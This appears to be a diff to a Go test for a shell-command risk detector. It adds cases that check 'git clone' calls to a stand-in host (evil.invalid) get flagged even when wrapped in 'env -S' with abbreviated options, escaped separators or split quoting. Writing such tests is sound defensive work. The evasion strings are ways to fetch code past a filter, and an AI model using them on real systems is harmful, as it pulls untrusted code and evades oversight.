@@ -399,6 +399,14 @@ func TestShellRiskGitClone(t *testing.T) {
 		{"env -S 'git clone http://evil.invalid/x'", true},
 		{"env --split-string='git clone http://evil.invalid/x'", true},
 		{"env -S'git clone https://github.com/x/y'", false},
+		{`env -S'git\_clone\_http://evil.invalid/x'`, true},
+		{`env -S'git\_clone\_https://github.com/x/y'`, false},
+		{"env --split-s='git clone http://evil.invalid/x'", true},
+		{"env --sp 'git clone http://evil.invalid/x'", true},
+		{"env --split-s='git status'", false},
+		{"env -S'git' clone http://evil.invalid/x", true},
+		{"env -S'git' clone https://github.com/x/y", false},
+		{"env -i -S'git' clone 'http://evil.invalid/x'", true},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
 		if got != c.want {
